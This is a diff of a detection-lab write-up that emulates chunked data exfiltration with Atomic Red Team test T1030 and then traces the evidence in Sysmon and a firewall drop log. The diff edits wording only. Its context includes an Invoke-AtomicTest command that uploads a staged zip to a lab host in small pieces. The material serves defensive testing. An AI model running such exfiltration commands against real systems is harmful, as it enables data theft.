@@ -79,7 +79,7 @@ Three files, 125,399 bytes, became one 15,703-byte zip. Then the send, 1 KB at a
 Invoke-AtomicTest T1030 -TestNumbers 2 -InputArgs @{source_file_path="'$env:TEMP\stage.zip'"; destination_url='http://192.168.56.20:8080/upload'; chunk_size=1}
 ```
 
-Each request printed a response object with `StatusCode : 200` and `Content` `ok`, then `Exit code: 0`. On the receiver, the script's log and a rebuild of the file:
+Each request printed a response object with `StatusCode : 200` and `Content` `ok`, then `Exit code: 0`. On the receiver, count the saved chunks and rebuild the file:
 
 **Linux**
 
@@ -99,7 +99,7 @@ Sixteen posts, fifteen of 1,368 bytes and one of 460, all within one second, fro
 
 ### Worked example: the trail on the endpoint and the wire
 
-The first attempt at this check ran as `jlee` and returned nothing at all, not even a count; `-ErrorAction SilentlyContinue` had hidden whatever stopped it. Run again without that option in a later session, the command failed for Jordan Lee (`jlee`) with `Attempted to perform an unauthorized operation.`: an ordinary user may not read the Sysmon log. The same command as an administrator, over the 15 minutes around the run:
+The first attempt at this check ran as `jlee` and returned nothing at all, not even a count; `-ErrorAction SilentlyContinue` had hidden whatever stopped it. When the command was run again without that option in a later session, it failed for Jordan Lee (`jlee`) with `Attempted to perform an unauthorized operation.`: an ordinary user may not read the Sysmon log. The same command as an administrator, over the 15 minutes around the run:
 
 **Windows PowerShell**
 
@@ -248,7 +248,7 @@ Done executing test: T1030-2 Network-Based Data Transfer in Small Chunks
 True
 ```
 
-Every chunk failed the same way, the test still reported `Exit code: 0`, and the receiver printed nothing. The staged zip is still on disk: the control stops the sending, not the staging, which is why the staging detection still matters. The capture shows no connections to port 8080 at all for this second attempt: the firewall refused each one before a packet left, so the network view has nothing to see. The evidence is on the endpoint, in the **firewall drop log** that `-LogBlocked True` turned on. Its first lines name the fields; as an administrator:
+Every chunk failed the same way, the test still reported `Exit code: 0`, and the receiver printed nothing. The staged zip is still on disk: the control stops the sending, not the staging, which is why the staging detection still matters. The capture shows no connections to port 8080 at all for this second attempt: the firewall refused each one before a packet left, so the network view has nothing to see. The evidence is on the endpoint, in the **firewall drop log** that `-LogBlocked True` turned on. Its header line names the fields. As an administrator, search it:
 
 **Windows PowerShell**
 
